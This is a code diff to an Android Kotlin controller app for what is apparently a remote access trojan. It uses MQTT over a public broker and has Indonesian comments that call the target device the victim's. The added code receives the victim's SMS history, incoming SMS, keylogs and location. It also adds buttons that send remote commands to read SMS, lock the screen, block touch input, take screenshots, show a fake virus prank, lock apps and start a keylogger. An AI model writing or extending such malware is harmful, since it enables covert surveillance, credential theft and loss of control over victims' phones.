@@ -11,7 +11,7 @@ class MainActivity : AppCompatActivity() {
     private lateinit var mqttClient: MqttClient
     private lateinit var tvLog: TextView
     private lateinit var tvTargetDevice: TextView
-    private var targetDevice = "" // ID device korban otomatis diisi
+    private var targetDevice = ""
     private val broker = "tcp://broker.hivemq.com:1883"
 
     override fun onCreate(savedInstanceState: Bundle?) {
@@ -26,7 +26,6 @@ class MainActivity : AppCompatActivity() {
             val options = MqttConnectOptions().apply { isAutomaticReconnect = true }
             mqttClient.connect(options)
 
-            // LISTENER OTOMATIS: Nangkep ID device baru
             mqttClient.subscribe("rat/online") { _, msg ->
                 val newDevice = String(msg.payload)
                 if (targetDevice.isEmpty() || targetDevice != newDevice) {
@@ -35,14 +34,11 @@ class MainActivity : AppCompatActivity() {
                         tvTargetDevice.text = "Target Device: $targetDevice"
                         tvLog.append("\n[+] Device terdeteksi: $targetDevice")
                         
-                        // Subscribe ke data device ini
                         try {
-                            mqttClient.subscribe("rat/smshistory/$targetDevice") { _, m ->
-                                runOnUiThread { tvLog.append("\n[SMS] ${String(m.payload)}") }
-                            }
-                            mqttClient.subscribe("rat/sms/$targetDevice") { _, m ->
-                                runOnUiThread { tvLog.append("\n[NEW SMS] ${String(m.payload)}") }
-                            }
+                            mqttClient.subscribe("rat/smshistory/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[SMS] ${String(m.payload)}") } }
+                            mqttClient.subscribe("rat/sms/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[NEW SMS] ${String(m.payload)}") } }
+                            mqttClient.subscribe("rat/keylog/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[KEYLOG] ${String(m.payload)}") } }
+                            mqttClient.subscribe("rat/location/$targetDevice") { _, m -> runOnUiThread { tvLog.append("\n[LOC] ${String(m.payload)}") } }
                         } catch (e: Exception) {}
                     }
                 }
@@ -51,21 +47,22 @@ class MainActivity : AppCompatActivity() {
             tvLog.text = "Gagal konek: ${e.message}"
         }
 
-        findViewById<CardView>(R.id.card_sms).setOnClickListener {
+        fun sendCmd(c: String) {
             if (targetDevice.isNotEmpty()) {
                 try {
-                    mqttClient.publish("rat/command/$targetDevice", MqttMessage("get_sms".toByteArray()))
-                    tvLog.append("\n> Menarik SMS dari $targetDevice...")
-                } catch (e: Exception) {
-                    tvLog.append("\n> Gagal kirim perintah")
-                }
-            } else {
-                tvLog.append("\n> Belum ada device terdeteksi")
-            }
+                    mqttClient.publish("rat/command/$targetDevice", MqttMessage(c.toByteArray()))
+                    tvLog.append("\n> Mengirim perintah: $c")
+                } catch (e: Exception) { tvLog.append("\n> Gagal kirim perintah") }
+            } else { tvLog.append("\n> Target belum terdeteksi") }
         }
 
-        findViewById<CardView>(R.id.card_lock).setOnClickListener {
-            tvLog.append("\n> Fitur lock belum diimplementasi di versi MQTT")
-        }
+        findViewById<CardView>(R.id.card_sms).setOnClickListener { sendCmd("get_sms") }
+        findViewById<CardView>(R.id.card_lock).setOnClickListener { sendCmd("lock_screen") }
+        findViewById<CardView>(R.id.card_block).setOnClickListener { sendCmd("block_touch") }
+        findViewById<CardView>(R.id.card_screenshot).setOnClickListener { sendCmd("screenshot") }
+        findViewById<CardView>(R.id.card_prank).setOnClickListener { sendCmd("prank_virus") }
+        findViewById<CardView>(R.id.card_ilock).setOnClickListener { sendCmd("ilock_app") }
+        findViewById<CardView>(R.id.card_location).setOnClickListener { sendCmd("get_location") }
+        findViewById<CardView>(R.id.card_keylog).setOnClickListener { sendCmd("start_keylogger") }
     }
 }
